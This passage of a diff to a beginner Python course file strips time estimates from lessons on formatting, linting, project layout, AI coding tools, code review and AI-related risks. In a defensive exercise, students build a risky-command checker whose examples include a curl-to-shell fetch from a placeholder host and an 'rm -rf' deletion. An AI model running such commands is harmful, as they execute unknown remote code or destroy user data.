        mac:["In Terminal: `cd bill-test`, then `source .venv/bin/activate`.","Update `bill.py` and `test_bill.py` as in this lesson. Run `python -m pytest`: `5 passed`.","Add `names.py` with `clean_name` (Lesson 2) and `test_names.py` with `from names import clean_name` and three tests, including an empty string.","Run `python -m pytest` again."],
        chromeos:["In the Linux Terminal: `cd bill-test`, then `source .venv/bin/activate`.","Update `bill.py` and `test_bill.py` as in this lesson (use a code editor, or `nano bill.py`). Run `python -m pytest`: `5 passed`.","Add `names.py` and `test_names.py` with three tests for `clean_name`, including an empty string.","Run `python -m pytest` again."],
@@ -715,7 +711,7 @@ ICA.addUnit({
    learn:[
     {h:"A shared layout: PEP 8", body:[
       {lead:"A style guide is a shared set of choices about how code looks, so that nobody wastes time on them."},
-      "**Time for this lesson:** about 12 minutes of reading and about 43 minutes of practice. Your turns 1 to 3 **work on a phone**. Your turn 4 and the Apply task **need a computer**.",
+      "Your turn 4 and the Apply task **need a computer**.",
       "A **style guide** covers things like how far to indent, where to put spaces and how long lines may be. The point isn’t that one choice is right. The point is that everyone in a project makes the **same** choices. PEP 8’s main layout rules for Python:",
       {list:[
         "Indent by **4 spaces** per level.",
@@ -727,7 +723,7 @@ ICA.addUnit({
       "This code runs, but it breaks most of those rules:",
       {code:['def area(w,h) :','  return w*h','prices=[ 4,5 ,6 ]','print( area(3,4),prices )'].join("\n"), lang:"py", label:"Messy layout", pylab:"pl-hello"},
       {ex:"12 [4, 5, 6]", label:"What it prints", mono:true},
-      {h:"Your turn 1 · works on a phone · about 6 minutes"},
+      {h:"Your turn 1"},
       "Tap **Copy** on the messy code and paste it into the scratch page. Run it: `12 [4, 5, 6]`. Now fix the layout by hand, using the five rules above: four spaces before `return`, spaces after commas and around `=` and `*`, no space before the colon or inside the brackets, and two empty lines after the function. Run again. The output must still be `12 [4, 5, 6]`. One answer is in the next section."
     ]},
     {h:"Formatters: layout done for you", body:[
@@ -739,7 +735,7 @@ ICA.addUnit({
     {h:"Linters: a proofreader for code", body:[
       "A **[[linter]]** reads your code **without running it** and warns about likely mistakes and risky patterns. For Python, **Ruff** (`ruff check`) and **Pylint** are examples; for JavaScript, **ESLint**. A linter finds things a formatter doesn’t care about. This file has a typo, `mesage`, on its last line:",
       {code:['import os','','','def greet(name):','    message = f"Hello, {name}!"','    print(mesage)'].join("\n"), lang:"py", label:"lint_me.py", pylab:"pl-hello"},
-      {h:"Your turn 2 · works on a phone · about 4 minutes"},
+      {h:"Your turn 2"},
       "Paste `lint_me.py` into the scratch page and run it. The Lab says that the program ran but printed nothing. **No error**, although there is a typo! The function is defined but never called, so Python never reaches the bad line.",
       "Now add two empty lines and `greet(\"Ana\")` at the end, and run again. This time the Lab shows `NameError` on line 6, and Python says `name 'mesage' is not defined. Did you mean: 'message'?`. The bug was there all along. It only showed up when that line ran.",
       "A linter finds this kind of bug **before** anything runs. Here is what Ruff reports for `lint_me.py` without the `greet(\"Ana\")` line:",
@@ -752,7 +748,7 @@ ICA.addUnit({
         "`[*]` means Ruff can fix that one for you with `ruff check --fix`."
       ]},
       "Without `--output-format concise`, Ruff prints a longer block for each problem, with the lines of code around it and a `help:` line. The information is the same.",
-      {h:"Your turn 3 · works on a phone · about 4 minutes"},
+      {h:"Your turn 3"},
       "Be the linter. In your Lab copy, fix all three problems by hand: delete the `import os` line (and the empty lines after it), and correct `mesage` to `message`. Keep the `greet(\"Ana\")` line. Run: `Hello, Ana!`."
     ]},
     {h:"On a computer: Ruff", body:[
@@ -763,7 +759,7 @@ ICA.addUnit({
         ["`ruff check --output-format concise .`","Lists likely mistakes in every Python file in this folder (`.` means “this folder”)"],
         ["`ruff check --fix .`","Fixes the problems marked `[*]` for you"]
       ]},
-      {h:"Your turn 4 · needs a computer · about 8 minutes"},
+      {h:"Your turn 4 · needs a computer"},
       {ol:[
         "In PowerShell (or Terminal): `cd bill-test`, activate the environment, and type `python -m pip install ruff`.",
         "Create `messy.py` with the messy code from this lesson (`notepad messy.py` on Windows).",
@@ -801,7 +797,7 @@ ICA.addUnit({
     ]}
    ],
    apply:{intro:"Try a real formatter and linter on your own code. Needs a computer; on a phone, format and lint by hand in the Python Lab.", tasks:[
-     {t:"Format and lint your own code (needs a computer; phone steps included; about 15 minutes)", how:{
+     {t:"Format and lint your own code (needs a computer; phone steps included)", how:{
        win:["These steps are for Windows 10 and 11. In PowerShell: `cd bill-test`, `.venv\\Scripts\\Activate.ps1`, and `python -m pip install ruff` if you haven’t yet.","Copy a script you wrote in Unit 8 or 10 into the folder. Make a messy copy on purpose (remove some spaces, use 2-space indents).","Run `ruff format` on the messy copy and open it to see what changed.","Run `ruff check --output-format concise .` and fix each finding. Then run your tests: `python -m pytest`."],
        mac:["In Terminal: `cd bill-test`, `source .venv/bin/activate`, and `python -m pip install ruff` if you haven’t yet.","Copy a script of your own into the folder, and make a messy copy.","Run `ruff format` on the messy copy, then `ruff check --output-format concise .`, and fix each finding.","Run `python -m pytest` to check that nothing broke."],
        chromeos:["In the Linux Terminal: `cd bill-test`, `source .venv/bin/activate`, and `python -m pip install ruff` if you haven’t yet.","Copy a script of your own into the folder, and make a messy copy.","Run `ruff format` on the messy copy, then `ruff check --output-format concise .`, and fix each finding.","Run `python -m pytest` to check that nothing broke."],
@@ -825,7 +821,7 @@ ICA.addUnit({
    learn:[
     {h:"A place for everything", body:[
       {lead:"A tidy project lets someone else, or you in a year, open the folder and understand it in a minute."},
-      "**Time for this lesson:** about 15 minutes of reading and about 45 minutes of practice. Your turns 1 and 3 **work on a phone**. Your turn 2 and parts of the Apply task **need a computer** with Git (Unit 7).",
+      "Your turn 2 and parts of the Apply task **need a computer** with Git (Unit 7).",
       "A few files appear in thousands of projects, so people know where to look. Here is a small Python project, a garden planner, laid out the simple way that works for a beginner: the program and its tests side by side in the top folder.",
       {fig:'<svg viewBox="0 0 340 352"><text x="10" y="18">garden-planner/</text><path class="d-ink" d="M18,26 L18,298" stroke-width="1.5"/><path class="d-ink" d="M18,42 L30,42 M18,70 L30,70 M18,98 L30,98 M18,126 L30,126 M18,154 L30,154 M18,182 L30,182 M18,210 L30,210 M18,246 L30,246 M18,282 L30,282" stroke-width="1.5"/><rect class="d-sage" x="34" y="30" width="138" height="24" rx="4" stroke-width="1.5"/><text x="42" y="47">README.md</text><text class="s" x="182" y="47">what it is, how to run it</text><rect class="d-sage" x="34" y="58" width="138" height="24" rx="4" stroke-width="1.5"/><text x="42" y="75">LICENSE</text><text class="s" x="182" y="75">what others may do</text><rect class="d-sage" x="34" y="86" width="138" height="24" rx="4" stroke-width="1.5"/><text x="42" y="103">requirements.txt</text><text class="s" x="182" y="103">packages it needs</text><rect class="d-sage" x="34" y="114" width="138" height="24" rx="4" stroke-width="1.5"/><text x="42" y="131">.gitignore</text><text class="s" x="182" y="131">what Git should skip</text><rect class="d-sage" x="34" y="142" width="138" height="24" rx="4" stroke-width="1.5"/><text x="42" y="159">planner.py</text><text class="s" x="182" y="159">the program</text><rect class="d-sage" x="34" y="170" width="138" height="24" rx="4" stroke-width="1.5"/><text x="42" y="187">test_planner.py</text><text class="s" x="182" y="187">its tests</text><rect class="d-sage" x="34" y="198" width="138" height="24" rx="4" stroke-width="1.5"/><text x="42" y="215">.env.example</text><text class="s" x="182" y="215">setting names, fake values</text><rect class="d-rose" x="34" y="234" width="138" height="24" rx="4" stroke-width="1.5" stroke-dasharray="5 4"/><text x="42" y="251">.venv/</text><text class="s" x="182" y="251">rebuilt from requirements</text><rect class="d-rose" x="34" y="270" width="138" height="24" rx="4" stroke-width="1.5" stroke-dasharray="5 4"/><text x="42" y="287">.env</text><text class="s" x="182" y="287">real secrets: never shared</text><rect class="d-sage" x="10" y="318" width="18" height="12" rx="2" stroke-width="1.5"/><text class="s" x="34" y="329">committed to Git</text><rect class="d-rose" x="160" y="318" width="18" height="12" rx="2" stroke-width="1.5" stroke-dasharray="4 3"/><text class="s" x="184" y="329">ignored: stays on</text><text class="s" x="184" y="344">your computer</text></svg>', alt:"A folder tree for a project called garden-planner. Committed to Git: README.md (what it is and how to run it), LICENSE (what others may do), requirements.txt (the packages it needs), .gitignore (what Git should skip), planner.py (the program), test_planner.py (its tests) and .env.example (setting names with fake values). Shown dashed and ignored by Git, staying on your computer: the .venv folder, which is rebuilt from requirements.txt, and the .env file holding real secrets, which is never shared.", cap:"A small layout. The dashed items exist on your computer but are listed in `.gitignore`, so they never reach the repository."},
       "Because `planner.py` and `test_planner.py` are in the same folder, the test file can say `from planner import …`, exactly as in Lesson 6. Bigger projects often move the code into a `src/` folder and the tests into `tests/`. That needs one more setup step, so keep them side by side for now.",
@@ -835,7 +831,7 @@ ICA.addUnit({
       "A **[[readme|README]]** is the first file people read. Code-hosting sites such as GitHub show it on the project’s main page. It is usually written in **Markdown** (`README.md`): plain text where a line that starts with `#` becomes a heading and a line that starts with `-` becomes a list item. A good README answers, briefly:",
       {code:['# Garden planner','','Plans which vegetables to sow each week,','from a list of beds and seeds.','','## Set up','','    python3 -m venv .venv','    source .venv/bin/activate','    python3 -m pip install -r requirements.txt','','On Windows, use py instead of python3 and','.venv\\Scripts\\Activate.ps1 to activate.','','## Run','','    python3 planner.py beds.csv','','## Test','','    python3 -m pytest','','## Settings','','Set WEATHER_API_KEY for frost warnings','(see .env.example).','','## License','','MIT. See LICENSE.'].join("\n"), lang:"txt", label:"README.md", cap:"What it is, how to set it up, run it and test it, what settings it needs, and the license. In Markdown, lines indented by four spaces show as code."},
       "Write it for someone who has never seen the project. The test of a README: could a classmate get it running without asking you anything?",
-      {h:"Your turn 1 · works on a phone · about 10 minutes"},
+      {h:"Your turn 1"},
       "Write a README for one of your Python Lab programs, for example `clean_name` with its tests. Use a notes app on your phone, or a code editor on a computer. Include at least four headings from the example: a one-line description, **Run**, **Test** and **License** (you can write “Not decided yet”). Under **Run**, write the exact command someone would type, such as `python3 names.py`."
     ]},
     {h:"Ignore the right files", body:[
@@ -843,7 +839,7 @@ ICA.addUnit({
       {code:['# Virtual environment (rebuild from requirements.txt)','.venv/','','# Python cache files','__pycache__/','','# Secrets stay on this computer','.env'].join("\n"), lang:"txt", label:".gitignore", cap:"Lines that start with `#` are comments. A `/` at the end matches a folder. For a JavaScript project, add `node_modules/`."},
       "`__pycache__/` is a folder that Python creates by itself to load your files faster. It is rebuilt whenever needed, so there’s no reason to share it.",
       "Check that it works before you commit: `git status` shouldn’t list `.venv` or `.env`, and `git check-ignore -v .env` names the rule that ignores it. If Git **already** tracks a file, adding it to `.gitignore` isn’t enough. Remove it from Git’s list with `git rm --cached .env` (the file stays on your disk), and commit. For a folder, add `-r`: `git rm -r --cached __pycache__`.",
-      {h:"Your turn 2 · needs a computer · about 8 minutes"},
+      {h:"Your turn 2 · needs a computer"},
       {ol:[
         "In PowerShell (or Terminal), go to your `bill-test` folder and type `git init` (Unit 7). If it is already a repository, that’s fine.",
         "Create `.gitignore` with the lines above (`notepad .gitignore` on Windows).",
@@ -862,7 +858,7 @@ ICA.addUnit({
         "`is None` asks whether the value is `None`. If so, the program explains what’s missing.",
         "The program never prints the key itself, only its length."
       ]},
-      {h:"Your turn 3 · works on a phone · about 4 minutes"},
+      {h:"Your turn 3"},
       "Type `weather.py` on the scratch page and run it. The Lab has no `WEATHER_API_KEY`, so you should see `Set WEATHER_API_KEY first (see README).` That is the program working correctly: it noticed the missing setting and said so, without crashing.",
       "On a computer, save `weather.py` in your `bill-test` folder, set the variable for one terminal window, and run the program there: in PowerShell, `$env:WEATHER_API_KEY = \"test-123\"` then `py weather.py`; on macOS or Linux, `export WEATHER_API_KEY=\"test-123\"` then `python3 weather.py`. You should see `Key loaded: 8 characters`. The setting lasts until you close that window.",
       {h:"The .env file"},
@@ -915,13 +911,13 @@ ICA.addUnit({
     ]}
    ],
    apply:{intro:"Turn your `bill-test` folder (or a program from Unit 8 or 10) into a tidy project. The Git steps need a computer; on a phone, you can write the README and the `.gitignore` in a notes app.", tasks:[
-     {t:"A tidy project (needs a computer; phone steps included; about 20 minutes)", how:{
+     {t:"A tidy project (needs a computer; phone steps included)", how:{
        win:["These steps are for Windows 10 and 11. In PowerShell, in your project folder: `git init` (if needed).","Create `.gitignore` with `.venv/`, `__pycache__/` and `.env`. Check with `git status` that `.venv` doesn’t appear.","Add your `README.md` from Your turn 1, and a `.env.example` if the program needs settings.","If any script contains a key or password, replace it with `os.environ.get(\"NAME\")`.","Commit: `git add .` and `git commit -m \"Tidy project files\"`."],
        mac:["In Terminal, in your project folder: `git init` (if needed).","Create `.gitignore` with `.venv/`, `__pycache__/` and `.env`, and check `git status`.","Add `README.md` and, if needed, `.env.example`. Move any secret into an environment variable.","Commit with a clear message."],
        chromeos:["In the Linux Terminal, in your project folder: `git init` (if needed).","Create `.gitignore` with `.venv/`, `__pycache__/` and `.env`, and check `git status`.","Add `README.md` and, if needed, `.env.example`. Move any secret into an environment variable.","Commit with a clear message."],
        phone:["Write the README in a notes app, and a `.gitignore` with the three lines from this lesson.","On GitHub’s website you can create a repository, choose a `.gitignore` template (Python) and a license, and edit the README in the browser."]
      }, write:"Paste your `.gitignore` and the first lines of your README."},
-     {t:"Choose a license (works on a phone, about 10 minutes)", how:["Read choosealicense.com and decide between MIT, GPLv3 or another option, or decide not to license your code (that’s allowed too).","Add a `LICENSE` file with the full text, and mention it in the README."], write:"Which license did you choose, and why?"}
+     {t:"Choose a license", how:["Read choosealicense.com and decide between MIT, GPLv3 or another option, or decide not to license your code (that’s allowed too).","Add a `LICENSE` file with the full text, and mention it in the README."], write:"Which license did you choose, and why?"}
    ], proof:"A project folder with code, tests, a README a stranger can follow, a `.gitignore` that keeps out `.venv` and `.env`, no secrets in the code, and a license decision."},
    read:[
      {book:"missing", where:"“Packaging and Shipping Code” → Configuration", note:"Why secrets never go into version control."}
@@ -939,7 +935,7 @@ ICA.addUnit({
    learn:[
     {h:"Three kinds of AI coding tool", body:[
       {lead:"AI coding tools are built on large language models: programs trained on huge amounts of text, including code, to continue text in a likely way."},
-      "**Time for this lesson:** about 15 minutes of reading and about 40 minutes of practice. Everything **works on a phone**. You don’t need an AI tool for this lesson: every task has a sample answer you can use instead.",
+      "You don’t need an AI tool for this lesson: every task has a sample answer you can use instead.",
       "A **[[large-language-model|large language model]]** has learned patterns from public text and code. So it can write, explain and change code. An **[[ai-coding-assistant|AI coding assistant]]** is any tool that uses one to help you program. They come in three broad kinds, and many products offer more than one:",
       {table:[
         ["Kind","What it does","Who is in control"],
@@ -981,17 +977,17 @@ ICA.addUnit({
         "**Small steps**: one function or one change at a time is far easier to check than a whole program."
       ]},
       {tip:"Before you paste anything into a prompt, remove secrets and other people’s personal data (Lesson 12). Use made-up sample data that has the same shape as the real thing."},
-      {h:"Your turn 1 · works on a phone · about 4 minutes"},
+      {h:"Your turn 1"},
       "The examples in a good prompt are also tests. Write them down **before** you have any code. On the scratch page, type:",
       {code:['assert clean_phone("07-12 34") == "071234"','assert clean_phone("0712") == "0712"','assert clean_phone("") == ""','print("All checks passed")'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       "Run it. The Lab stops with `NameError` on line 1: `name 'clean_phone' is not defined`. That is expected: the function doesn’t exist yet. Your tests are ready and waiting for it.",
-      {h:"Your turn 2 · works on a phone · about 6 minutes"},
+      {h:"Your turn 2"},
       "In a notes app, write your own prompt for a different function: `count_vowels(text)`, which counts the letters a, e, i, o and u. Include context, at least one rule, two examples with their expected answers (one of them an edge case, such as an empty string), and a request to explain. One model prompt is at the start of the next section."
     ]},
     {h:"Using AI help while you learn", body:[
       "One model prompt for Your turn 2. Yours will be different. It should have the same parts:",
       {ex:"I’m a beginner learning Python. Write count_vowels(text), which returns how many of the letters a, e, i, o, u are in text.\n- Count capital letters too.\n- Use only the standard library, and a simple loop I can follow.\nExamples: count_vowels(\"Banana\") should return 3, and count_vowels(\"\") should return 0.\nExplain each line.", label:"A model prompt", mono:true},
-      {h:"Your turn 3 · works on a phone · about 6 minutes"},
+      {h:"Your turn 3"},
       "Now give your Your turn 1 tests a function. If you are allowed to use an AI tool and want to, send it the useful prompt above and paste the function it gives you **above** your asserts. Otherwise, type this sample answer above them:",
       {code:['def clean_phone(text):','    return text.replace(" ", "").replace("-", "")'].join("\n"), lang:"py", label:"A sample answer", pylab:"pl-hello"},
       "After the `return` line, press [[kbd:Enter]] three times and tap **⌫** 4 times, so the asserts start at the left edge. Run: `All checks passed`. (`.replace(\" \", \"\")` replaces every space with nothing, from Unit 8.) If an AI answer fails one of your tests, don’t fix the test: Lesson 10 is about exactly that.",
@@ -1043,7 +1039,7 @@ ICA.addUnit({
     ]}
    ],
    apply:{intro:"Practice asking well. Works on a phone. Use an AI tool only if you are allowed to and want to, and paste no private data.", tasks:[
-     {t:"Tests first, then a function (works on a phone, about 15 minutes)", how:["Choose a small function you need, or use `count_vowels` from Your turn 2.","In the scratch page, write at least three `assert` tests for it, including an edge case, and `print(\"All checks passed\")`. Run: you get a `NameError`, because the function doesn’t exist yet.","Write the function yourself first. Run your tests.","If you use an AI tool: send your prompt from Your turn 2 in a new chat, paste its function in place of yours, and run the same tests. Compare the two versions."], write:"Paste your prompt and your tests. Did your function pass? Did the AI one?"}
+     {t:"Tests first, then a function", how:["Choose a small function you need, or use `count_vowels` from Your turn 2.","In the scratch page, write at least three `assert` tests for it, including an edge case, and `print(\"All checks passed\")`. Run: you get a `NameError`, because the function doesn’t exist yet.","Write the function yourself first. Run your tests.","If you use an AI tool: send your prompt from Your turn 2 in a new chat, paste its function in place of yours, and run the same tests. Compare the two versions."], write:"Paste your prompt and your tests. Did your function pass? Did the AI one?"}
    ], proof:"A prompt with context, a rule, two examples and a request to explain, and at least three tests written before the function."},
    read:[
      {book:"missing", where:"“Agentic Coding” → How AI models and agents work; Use cases"},
@@ -1062,7 +1058,6 @@ ICA.addUnit({
    learn:[
     {h:"The review loop", body:[
       {lead:"Reading a change carefully before you accept it is called code review. With AI tools, you review the tool’s work."},
-      "**Time for this lesson:** about 15 minutes of reading and about 45 minutes of practice. Everything **works on a phone**.",
       "**[[code-review|Code review]]** is what teams do for each other’s work before it becomes part of a project. The method is the same whether the code came from an AI tool, a website or a classmate:",
       {fig:'<svg viewBox="0 0 340 404"><defs><marker id="t2u10a2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="d-inkf" d="M0,0 L10,5 L0,10 z"/></marker></defs><rect class="d-lup" x="60" y="10" width="200" height="50" rx="10" stroke-width="2"/><text x="160" y="32" text-anchor="middle">1. Ask</text><text class="s" x="160" y="50" text-anchor="middle">context, rules, an example</text><path class="d-ink" d="M160,60 L160,80" stroke-width="2" marker-end="url(#t2u10a2)"/><rect class="d-lup" x="60" y="84" width="200" height="50" rx="10" stroke-width="2"/><text x="160" y="106" text-anchor="middle">2. Read every line</text><text class="s" x="160" y="124" text-anchor="middle">does it do what I asked?</text><path class="d-ink" d="M160,134 L160,154" stroke-width="2" marker-end="url(#t2u10a2)"/><rect class="d-gold" x="60" y="158" width="200" height="50" rx="10" stroke-width="2"/><text x="160" y="180" text-anchor="middle">3. Run and test it</text><text class="s" x="160" y="198" text-anchor="middle">edge cases too</text><path class="d-ink" d="M160,208 L160,228" stroke-width="2" marker-end="url(#t2u10a2)"/><rect class="d-gold" x="60" y="232" width="200" height="50" rx="10" stroke-width="2"/><text x="160" y="254" text-anchor="middle">4. Understand it</text><text class="s" x="160" y="272" text-anchor="middle">could I explain each line?</text><path class="d-ink" d="M160,282 L160,302" stroke-width="2" marker-end="url(#t2u10a2)"/><rect class="d-sage" x="60" y="306" width="200" height="50" rx="10" stroke-width="2"/><text x="160" y="328" text-anchor="middle">5. Keep it</text><text class="s" x="160" y="346" text-anchor="middle">commit with a clear message</text><path class="d-soft" d="M60,183 L30,183 L30,35 L56,35" stroke-width="2" stroke-dasharray="5 4" marker-end="url(#t2u10a2)"/><path class="d-soft" d="M60,257 L30,257 L30,183" stroke-width="2" stroke-dasharray="5 4"/><path class="d-soft" d="M60,109 L30,109" stroke-width="2" stroke-dasharray="5 4"/><text class="s" x="270" y="114">wrong?</text><text class="s" x="270" y="188">fails?</text><text class="s" x="270" y="262">unclear?</text><path class="d-ink" d="M266,109 L262,109 M266,183 L262,183 M266,257 L262,257" stroke-width="1.5"/><text class="s" x="170" y="380" text-anchor="middle">Any “no” sends you back: fix it, ask again</text><text class="s" x="170" y="396" text-anchor="middle">with more detail, or write it yourself.</text></svg>', alt:"A vertical loop of five steps. 1, Ask, with context, rules and an example. 2, Read every line: does it do what I asked? 3, Run and test it, edge cases too. 4, Understand it: could I explain each line? 5, Keep it: commit with a clear message. A line on the left leads back from steps 2, 3 and 4 to step 1, labeled wrong, fails and unclear. Any no sends you back to fix it, ask again with more detail, or write it yourself.", cap:"The review loop. Code only reaches step 5 after you have read it, tested it and understood it."},
       {key:"You are responsible for every line you keep, whoever or whatever wrote it."}
@@ -1071,7 +1066,7 @@ ICA.addUnit({
       "Mei asked a chat assistant for “a function that averages quiz scores”. Some students missed the quiz, so their score is `None`. Here is the kind of answer a vague request can get. It looks reasonable:",
       {code:['def average(scores):','    total = 0','    for s in scores:','        if s:','            total += s','    return total / len(scores)','','','print(average([8, None, 6]))','print(average([]))'].join("\n"), lang:"py", label:"An AI suggestion, unreviewed", pylab:"pl-hello"},
       "`total += s` is a short way to write `total = total + s`. `if s:` is True for any number except 0, and False for `None`.",
-      {h:"Your turn 1 · works on a phone · about 6 minutes"},
+      {h:"Your turn 1"},
       "Paste the suggestion into the scratch page (tap **Copy**) and run it. You should see:",
       {ex:"4.666666666666667\nZeroDivisionError · line 6", label:"What the Lab shows", mono:true},
       "Two problems. Mei wanted `average([8, None, 6])` to be 7: the average of the two real scores. And an empty list crashes. Now **read** the code slowly to find why:",
@@ -1082,11 +1077,11 @@ ICA.addUnit({
       ]}
     ]},
     {h:"Test it, then fix it", body:[
-      {h:"Your turn 2 · works on a phone · about 5 minutes"},
+      {h:"Your turn 2"},
       "Delete the two `print` lines at the end of your Lab copy, and add three tests in their place. Each one says what Mei actually wants:",
       {code:['assert average([0, 10]) == 5, "0 is a real score"','assert average([8, None, 6]) == 7, "skip None"','assert average([]) is None, "empty list"','print("All checks passed")'].join("\n"), lang:"py", label:"Add these lines", pylab:"pl-hello"},
       "Run it. The first test passes (the luck mentioned above). The second fails: the Lab shows `AssertionError` on line 10, and Python says `skip None`. The test has proved the bug. (`is None` asks whether a value is `None`.)",
-      {h:"Your turn 3 · works on a phone · about 10 minutes"},
+      {h:"Your turn 3"},
       "Here is a reviewed and fixed version. Replace the old function with it, keep your three tests below it, and run:",
       {code:['def average(scores):','    """Return the mean of scores, skipping None.','','    Return None if there are no real scores.','    """','    real = []','    for s in scores:','        if s is not None:','            real.append(s)','    if len(real) == 0:','        return None','    return sum(real) / len(real)'].join("\n"), lang:"py", label:"Reviewed and fixed", pylab:"pl-hello"},
       "You can leave out the docstring while you type. After `real.append(s)`, press [[kbd:Enter]] and tap **⌫** 8 times, so `if len(real) == 0:` lines up with `for`. After `return None`, press [[kbd:Enter]] and tap **⌫** 4 times. Run: `All checks passed`.",
@@ -1110,7 +1105,7 @@ ICA.addUnit({
       "The “wrong assumptions” row is a kind of **bias**. Models learn from existing code, including its blind spots. So generated code may assume that names use only the letters A to Z, or that everyone has exactly two names.",
       {h:"Check the documentation"},
       "When suggested code uses a function you don’t know, look it up in the **official documentation** before you trust it: docs.python.org for Python, or the package’s own documentation site. You can also ask the tool “Which documentation page describes this?”, then open that page yourself. If the page doesn’t exist, or doesn’t say that, trust the documentation, not the chat.",
-      {h:"Your turn 4 · works on a phone · about 4 minutes"},
+      {h:"Your turn 4"},
       "An AI answer used `statistics.middle()` to find the middle value of a list. Type this on the scratch page and run it:",
       {code:['import statistics','','print(statistics.middle([3, 1, 2]))'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       "The Lab stops with `AttributeError` on line 3, and Python says `module 'statistics' has no attribute 'middle'`. The function was invented. The real one, which you’d find in the `statistics` page at docs.python.org, is `median`. Change `middle` to `median` and run again: `2`."
@@ -1148,7 +1143,7 @@ ICA.addUnit({
     ]}
    ],
    apply:{intro:"Review a piece of AI-written code for real, or one from a classmate or a website. Works on a phone in the Python Lab.", tasks:[
-     {t:"Run the review loop (works on a phone, about 20 minutes)", how:["Get a short function: from an AI tool if you are allowed to use one (ask for something small, such as `count_vowels` from Lesson 9), from a website, or from a classmate.","Read every line. Mark anything you can’t explain, and look up one unfamiliar function at docs.python.org.","Write at least three `assert` tests in the Lab, including two edge cases, **before** you run the function. Then run them.","If a test fails, decide which is wrong: the code or your test. Fix the code, ask again with more detail, or write it yourself.","Finally, rewrite the function from memory, without looking, and run your tests on your version."], write:"What did your review find? Which line did you need to look up or have explained?"}
+     {t:"Run the review loop", how:["Get a short function: from an AI tool if you are allowed to use one (ask for something small, such as `count_vowels` from Lesson 9), from a website, or from a classmate.","Read every line. Mark anything you can’t explain, and look up one unfamiliar function at docs.python.org.","Write at least three `assert` tests in the Lab, including two edge cases, **before** you run the function. Then run them.","If a test fails, decide which is wrong: the code or your test. Fix the code, ask again with more detail, or write it yourself.","Finally, rewrite the function from memory, without looking, and run your tests on your version."], write:"What did your review find? Which line did you need to look up or have explained?"}
    ], proof:"A reviewed function with at least three tests (two of them edge cases), notes on what the review found, and your own rewrite that passes the same tests."},
    read:[
      {book:"missing", where:"“Agentic Coding” → What to watch out for"}
@@ -1166,7 +1161,6 @@ ICA.addUnit({
    learn:[
     {h:"Invented packages", body:[
       {lead:"AI tools sometimes invent package names. Someone else can then publish a real package with that name."},
-      "**Time for this lesson:** about 15 minutes of reading and about 35 minutes of practice. Everything **works on a phone**.",
       "Lesson 10 showed that AI tools sometimes invent function names. They also invent **package** names. A **[[hallucinated-package|hallucinated package]]** is a package an AI tool suggests that doesn’t exist.",
       "Researchers who presented at the USENIX Security Symposium in 2025 tested 16 code-writing AI models on 576,000 code samples in Python and JavaScript. On average, at least 5.2% of the packages suggested by commercial models were invented. For open-source models, it was 21.7%. In a follow-up test, they repeated 500 prompts that had produced invented names, ten times each. 43% of the invented names came back in all ten runs.",
       "That repetition is what makes it dangerous:",
@@ -1178,7 +1172,7 @@ ICA.addUnit({
         "**Prefer what you know:** Python’s standard library, or well-known packages that official documentation or your course mentions.",
         "**Write it down** in `requirements.txt` with its version (Lesson 5), so everyone installs the same checked package."
       ]},
-      {h:"Your turn 1 · works on a phone · about 5 minutes"},
+      {h:"Your turn 1"},
       "In your phone’s browser, open **pypi.org/project/pytest/**. Find three things on the page: a link to the source code (look under **Project links** or **Project details**), the release history, and the date of the newest release. Then try **pypi.org/project/csv-tidy-pro-helper/**, a name made up for this lesson. If PyPI says the page isn’t found, the package doesn’t exist. If a page does appear for a name you thought was invented, that is the warning sign: don’t install it."
     ]},
     {h:"Prompt injection", body:[
@@ -1202,11 +1196,11 @@ ICA.addUnit({
         ["Anything that sends files or keys to a web address","Your data could be leaving your computer."]
       ]},
       {key:"Approval prompts only protect you if you read them. Never switch them off on a computer that holds anything you care about. Fully automatic modes belong only in a separate, throw-away environment, such as a virtual machine."},
-      {h:"Your turn 2 · works on a phone · about 6 minutes"},
+      {h:"Your turn 2"},
       "Here is a small reminder list in code. It doesn’t make anything safe, but writing it is good practice with lists, loops and tests. Type it on the scratch page:",
       {code:['RISKY = ["rm -rf", "sudo ", "| sh", "| bash", "--force"]','','','def needs_a_closer_look(command):','    for pattern in RISKY:','        if pattern in command:','            return True','    return False','','','print(needs_a_closer_look("python3 -m pytest"))','print(needs_a_closer_look("curl -s https://get.example.net/fix.sh | sh"))'].join("\n"), lang:"py", label:"Type this", pylab:"pl-hello"},
       "After `return True`, press [[kbd:Enter]] and tap **⌫** 8 times, so `return False` lines up with `for`. Run it: you should see `False`, then `True`. `pattern in command` is True when the pattern appears anywhere inside the command text (Unit 8).",
-      {h:"Your turn 3 · works on a phone · about 5 minutes"},
+      {h:"Your turn 3"},
       "Replace the two `print` lines with four tests:",
       {code:['assert needs_a_closer_look("rm -rf ~/projects")','assert needs_a_closer_look("git push --force")','assert not needs_a_closer_look("git diff")','assert needs_a_closer_look("pip install pytest-magicfix"), "new package"','print("All checks passed")'].join("\n"), lang:"py", label:"Add these lines", pylab:"pl-hello"},
       "Run it. The Lab stops with `AssertionError` on line 14, and Python says `new package`: the list doesn’t include installs yet. Fix the **code**, not the test: add `\"pip install\"` to the `RISKY` list on line 1 (with a comma before it). Run again: `All checks passed`.",
@@ -1250,8 +1244,8 @@ ICA.addUnit({
     ]}
    ],
    apply:{intro:"Make the safety checks a habit. Works on a phone.", tasks:[
-     {t:"Investigate two packages (works on a phone, about 10 minutes)", how:["Pick a package that an AI assistant or a tutorial suggested to you, or use `requests`.","Open pypi.org/project/NAME. Note: does it link to a source repository and documentation? When was the first release? Does the name match the documentation exactly?","Look up a second, well-known package, such as `pytest`, and compare.","Do **not** install anything; just look."], write:"What did you find for each package? Would you install them?"},
-     {t:"Your own command checker (works on a phone, about 10 minutes)", how:["In the scratch page, start from `needs_a_closer_look` and its tests.","Add one more pattern from this lesson’s table, such as `npm install`, and a test that proves it is caught.","Add a test for a harmless command that must **not** be caught, such as `git status`."], write:"Paste your list of patterns and your tests."}
+     {t:"Investigate two packages", how:["Pick a package that an AI assistant or a tutorial suggested to you, or use `requests`.","Open pypi.org/project/NAME. Note: does it link to a source repository and documentation? When was the first release? Does the name match the documentation exactly?","Look up a second, well-known package, such as `pytest`, and compare.","Do **not** install anything; just look."], write:"What did you find for each package? Would you install them?"},
